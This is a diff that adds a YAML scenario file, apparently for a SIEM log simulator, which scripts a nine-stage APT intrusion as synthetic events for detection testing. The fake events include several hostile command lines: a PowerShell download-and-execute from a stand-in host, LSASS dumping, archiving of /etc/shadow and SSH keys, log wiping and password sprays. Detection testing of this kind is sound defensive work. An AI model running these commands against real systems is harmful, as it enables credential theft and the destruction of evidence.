@@ -1,0 +1,436 @@
+name: apt-intrusion
+description: >
+  Nine-stage intrusion ported from rst-attack-sim (verified on QRadar 7.6 CE).
+  45.142.212.100 scans the perimeter, phishes j.chen on WS-FIN-07, beacons to C2
+  185.220.101.4, dumps LSASS, sprays DC01, moves laterally as svc_backup, keys
+  into srv-app01, persists, exfiltrates the Finance share, then clears its tracks.
+  A second unrelated actor (91.240.118.66) runs a parallel incident.
+modality: events
+
+stages:
+  - id: 1
+    name: recon
+    mitre: [T1595.001, T1046]
+    note: External nmap of the perimeter; ASA denies all. Fires "Excessive Firewall Denies" + "Host Port Scan".
+    gap_after: 90
+    steps:
+      - do: port_sweep
+        src: "45.142.212.100"
+        dst: "10.10.1.10"
+        sweeps: 4
+        step_pause: 0.35
+        sweep_gap: 5
+
+  - id: 2
+    name: initial_access
+    mitre: [T1566.001, T1204.002, T1059.001]
+    note: j.chen opens the invoice .docm; macro spawns encoded PowerShell, stager pulled from C2.
+    gap_after: 60
+    steps:
+      - do: win_logon_success
+        host: WS-FIN-07
+        user: j.chen
+        src_ip: "127.0.0.1"
+        logon_type: 2
+        ws: WS-FIN-07
+        sid: S-1-5-21-1-2-3-1201
+        pause: 20
+      - do: win_proc_create
+        host: WS-FIN-07
+        user: j.chen
+        proc: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE'
+        parent: 'C:\Windows\explorer.exe'
+        cmdline: '"C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE" /n "C:\Users\j.chen\Downloads\Invoice_Q3_2026.docm"'
+        pause: 35
+      - do: win_proc_create
+        host: WS-FIN-07
+        user: j.chen
+        proc: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        parent: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE'
+        cmdline: "%%PSENC%%IEX (New-Object Net.WebClient).DownloadString('https://cdn-static-update.com/u/ld.ps1')"
+        pause: 3
+      - do: net_traffic
+        src: "10.10.20.57"
+        dst: "185.220.101.4"
+        dport: 443
+        user: j.chen
+        app: ssl
+        sent: 1180
+        recv: 48210
+        pause: 4
+      - do: win_proc_create
+        host: WS-FIN-07
+        user: j.chen
+        proc: 'C:\Windows\System32\rundll32.exe'
+        parent: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        cmdline: 'rundll32.exe C:\Users\j.chen\AppData\Roaming\Microsoft\Windows\Themes\theme.dll,DllRegisterServer'
+
+  - id: 3
+    name: c2_beacon
+    mitre: [T1071.001, T1573]
+    note: >
+      C2 heartbeat WS-FIN-07 -> 185.220.101.4:443, tiny regular payloads. In the
+      Python original this runs concurrently under later stages; here it is a
+      compact burst before lateral movement. ponytail: no true concurrency in v1.
+    gap_after: 20
+    steps:
+      - do: firewall_built
+        inside_ip: "10.10.20.57"
+        inside_port: 52000
+        outside_ip: "185.220.101.4"
+        outside_port: 443
+        conn: 700000
+        repeat: 5
+        pause: 2
+      - do: firewall_teardown
+        inside_ip: "10.10.20.57"
+        inside_port: 52000
+        outside_ip: "185.220.101.4"
+        outside_port: 443
+        conn: 700000
+        bytes: 1396
+        repeat: 5
+      - do: net_traffic
+        src: "10.10.20.57"
+        dst: "185.220.101.4"
+        dport: 443
+        user: j.chen
+        app: ssl
+        sent: 612
+        recv: 768
+        repeat: 5
+        pause: 3
+
+  - id: 4
+    name: credentials
+    mitre: [T1003.001, T1110.003]
+    note: LSASS dump on the workstation, then a password spray against DC01. Fires "Multiple Login Failures".
+    gap_after: 60
+    steps:
+      - do: win_proc_create
+        host: WS-FIN-07
+        user: j.chen
+        proc: 'C:\Users\j.chen\AppData\Local\Temp\pd.exe'
+        parent: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        cmdline: 'pd.exe -accepteula -ma lsass.exe C:\Users\j.chen\AppData\Local\Temp\ls.dmp'
+        pause: 15
+      - do: win_proc_create
+        host: WS-FIN-07
+        user: j.chen
+        proc: 'C:\Windows\System32\rundll32.exe'
+        parent: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+        cmdline: 'rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 712 C:\Users\j.chen\AppData\Local\Temp\l2.dmp full'
+        pause: 30
+      - do: password_spray
+        dst: DC01
+        src_ip: "10.10.20.57"
+        ws: WS-FIN-07
+        rounds: 3
+        step_pause: 0.8
+        round_gap: 10
+        users:
+          - administrator
+          - svc_backup
+          - svc_sql
+          - it.admin
+          - m.zhang
+          - l.wang
+          - h.liu
+          - backup
+          - helpdesk
+          - finance.share
+          - svc_scan
+          - sysadmin
+          - j.chen
+          - r.zhou
+          - svc_ad
+      - do: win_logon_success
+        host: DC01
+        user: svc_backup
+        src_ip: "10.10.20.57"
+        logon_type: 3
+        ws: WS-FIN-07
+        pause: 5
+
+  - id: 5
+    name: lateral_movement
+    mitre: [T1021.002, T1021.004, T1570]
+    note: svc_backup (PsExec) onto FILE01 and DC01; ssh brute then key login on srv-app01. Fires "Failures Followed By Success".
+    gap_after: 60
+    steps:
+      - do: win_logon_success
+        host: FILE01
+        user: svc_backup
+        src_ip: "10.10.20.57"
+        logon_type: 3
+        ws: WS-FIN-07
+      - do: win_special_logon
+        host: FILE01
+        user: svc_backup
+      - do: win_service_install
+        host: FILE01
+        svc: PSEXESVC
+        path: '%SystemRoot%\PSEXESVC.exe'
+        pause: 3
+      - do: win_proc_create
+        host: FILE01
+        user: svc_backup
+        proc: 'C:\Windows\System32\cmd.exe'
+        parent: 'C:\Windows\PSEXESVC.exe'
+        cmdline: 'cmd.exe /c whoami /all && net group "Domain Admins" /domain'
+      - do: net_traffic
+        src: "10.10.20.57"
+        dst: "10.10.1.20"
+        dport: 445
+        user: svc_backup
+        app: msrpc
+        sent: 24100
+        recv: 18800
+        pause: 25
+      - do: win_logon_success
+        host: DC01
+        user: svc_backup
+        src_ip: "10.10.20.57"
+        logon_type: 3
+        ws: WS-FIN-07
+      - do: win_special_logon
+        host: DC01
+        user: svc_backup
+      - do: win_service_install
+        host: DC01
+        svc: PSEXESVC
+        path: '%SystemRoot%\PSEXESVC.exe'
+        pause: 3
+      - do: win_proc_create
+        host: DC01
+        user: svc_backup
+        proc: 'C:\Windows\System32\cmd.exe'
+        parent: 'C:\Windows\PSEXESVC.exe'
+        cmdline: 'cmd.exe /c whoami /all && net group "Domain Admins" /domain'
+        pause: 25
+      - do: ssh_brute
+        host: srv-app01
+        user: deploy
+        src_ip: "10.10.20.57"
+        base_port: 41000
+        count: 8
+        step_pause: 2.5
+      - do: ssh_accept_pubkey
+        host: srv-app01
+        user: deploy
+        src_ip: "10.10.20.57"
+        port: 41010
+      - do: net_traffic
+        src: "10.10.20.57"
+        dst: "10.10.2.15"
+        dport: 22
+        user: j.chen
+        app: ssh
+        sent: 9800
+        recv: 14200
+
+  - id: 6
+    name: persistence
+    mitre: [T1136.001, T1053.003, T1548.003]
+    note: Root via sudo, new sysadm account in sudo group, cron backdoor, C2 IP logs straight in.
+    gap_after: 90
+    steps:
+      - do: linux_log
+        host: srv-app01
+        pri: 86
+        prog: sudo
+        msg: "  deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/bash"
+        pause: 8
+      - do: linux_log
+        host: srv-app01
+        pri: 86
+        prog: "useradd[4021]"
+        msg: "new user: name=sysadm, UID=1002, GID=1002, home=/home/sysadm, shell=/bin/bash"
+        pause: 3
+      - do: linux_log
+        host: srv-app01
+        pri: 86
+        prog: "usermod[4030]"
+        msg: "add 'sysadm' to group 'sudo'"
+      - do: linux_log
+        host: srv-app01
+        pri: 86
+        prog: "passwd[4033]"
+        msg: "pam_unix(passwd:chauthtok): password changed for sysadm"
+        pause: 5
+      - do: linux_log
+        host: srv-app01
+        pri: 78
+        prog: "CRON[4100]"
+        msg: "(root) CMD (/usr/local/bin/.cache/update.sh >/dev/null 2>&1)"
+      - do: linux_log
+        host: srv-app01
+        pri: 86
+        prog: sudo
+        msg: "  deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/crontab -e"
+        pause: 40
+      - do: firewall_built
+        inside_ip: "10.10.2.15"
+        inside_port: 22
+        outside_ip: "185.220.101.4"
+        outside_port: 40111
+        conn: 800001
+      - do: ssh_accept_password
+        host: srv-app01
+        user: sysadm
+        src_ip: "185.220.101.4"
+        port: 40111
+      - do: linux_log
+        host: srv-app01
+        pri: 86
+        prog: sudo
+        msg: "   sysadm : TTY=pts/1 ; PWD=/home/sysadm ; USER=root ; COMMAND=/usr/bin/tar czf /tmp/.k.tgz /etc/shadow /root/.ssh"
+
+  - id: 7
+    name: exfiltration
+    mitre: [T1048, T1567, T1071.001]
+    note: robocopy over the Finance share, then bulk egress to C2 over 443, plus an SSH tunnel to the attacker.
+    gap_after: 30
+    steps:
+      - do: win_file_access
+        host: FILE01
+        user: svc_backup
+        path: 'D:\Finance\2026\Q3_payroll.xlsx'
+        proc: 'C:\Windows\System32\robocopy.exe'
+        pause: 1.5
+      - do: win_file_access
+        host: FILE01
+        user: svc_backup
+        path: 'D:\Finance\2026\board_minutes_2026-08.docx'
+        proc: 'C:\Windows\System32\robocopy.exe'
+        pause: 1.5
+      - do: win_file_access
+        host: FILE01
+        user: svc_backup
+        path: 'D:\Finance\2026\bank_tokens.csv'
+        proc: 'C:\Windows\System32\robocopy.exe'
+        pause: 1.5
+      - do: win_file_access
+        host: FILE01
+        user: svc_backup
+        path: 'D:\Finance\2026\employee_master.xlsx'
+        proc: 'C:\Windows\System32\robocopy.exe'
+        pause: 1.5
+      - do: win_file_access
+        host: FILE01
+        user: svc_backup
+        path: 'D:\Finance\2026\salary_bands.xlsx'
+        proc: 'C:\Windows\System32\robocopy.exe'
+        pause: 10
+      - do: firewall_built
+        inside_ip: "10.10.1.20"
+        inside_port: 60000
+        outside_ip: "185.220.101.4"
+        outside_port: 443
+        conn: 900000
+        repeat: 6
+        pause: 3
+      - do: firewall_teardown
+        inside_ip: "10.10.1.20"
+        inside_port: 60000
+        outside_ip: "185.220.101.4"
+        outside_port: 443
+        conn: 900000
+        bytes: 391000000
+        duration: "0:06:40"
+        repeat: 6
+      - do: net_traffic
+        src: "10.10.1.20"
+        dst: "185.220.101.4"
+        dport: 443
+        user: svc_backup
+        app: ssl
+        sent: 391000000
+        recv: 152000
+        repeat: 6
+        pause: 20
+      - do: firewall_built
+        inside_ip: "10.10.20.57"
+        inside_port: 53210
+        outside_ip: "45.142.212.100"
+        outside_port: 22
+        conn: 900100
+      - do: net_traffic
+        src: "10.10.20.57"
+        dst: "45.142.212.100"
+        dport: 22
+        user: j.chen
+        app: ssh
+        sent: 44800
+        recv: 12100
+
+  - id: 8
+    name: anti_forensics
+    mitre: [T1070.001, T1562.001]
+    note: Audit log cleared on DC01, audit policy gutted, /var/log wiped on srv-app01.
+    gap_after: 0
+    steps:
+      - do: win_audit_policy_change
+        host: DC01
+        user: svc_backup
+        pause: 5
+      - do: win_log_clear
+        host: DC01
+        user: svc_backup
+        pause: 8
+      - do: linux_log
+        host: srv-app01
+        pri: 86
+        prog: sudo
+        msg: "   sysadm : TTY=pts/1 ; PWD=/home/sysadm ; USER=root ; COMMAND=/bin/rm -rf /var/log/auth.log /var/log/secure /var/log/wtmp /root/.bash_history"
+      - do: linux_log
+        host: srv-app01
+        pri: 86
+        prog: sudo
+        msg: "   sysadm : TTY=pts/1 ; PWD=/home/sysadm ; USER=root ; COMMAND=/usr/bin/systemctl stop rsyslog"
+
+  - id: 9
+    name: incident_b
+    mitre: [T1595, T1110.001, T1021.001]
+    note: A second, unrelated actor (91.240.118.66) scans the DMZ and brute-forces srv-app01; a rogue host RDP-sprays DC01.
+    gap_after: 0
+    steps:
+      - do: port_sweep
+        src: "91.240.118.66"
+        dst: "10.10.30.9"
+        sweeps: 4
+        step_pause: 0.3
+        sweep_gap: 4
+      - do: ssh_brute
+        host: srv-app01
+        user: oracle
+        src_ip: "91.240.118.66"
+        base_port: 52000
+        count: 12
+        step_pause: 2
+      - do: firewall_built
+        inside_ip: "10.10.2.15"
+        inside_port: 22
+        outside_ip: "91.240.118.66"
+        outside_port: 52020
+        conn: 900500
+      - do: ssh_accept_password
+        host: srv-app01
+        user: oracle
+        src_ip: "91.240.118.66"
+        port: 52020
+        pause: 6
+      - do: password_spray
+        dst: DC01
+        src_ip: "10.10.20.99"
+        ws: WS-UNKNOWN
+        rounds: 3
+        step_pause: 1.2
+        round_gap: 3
+        users:
+          - administrator
+          - backup_admin
+          - sqlsvc
+          - helpdesk
+          - svc_scan
+          - it.admin
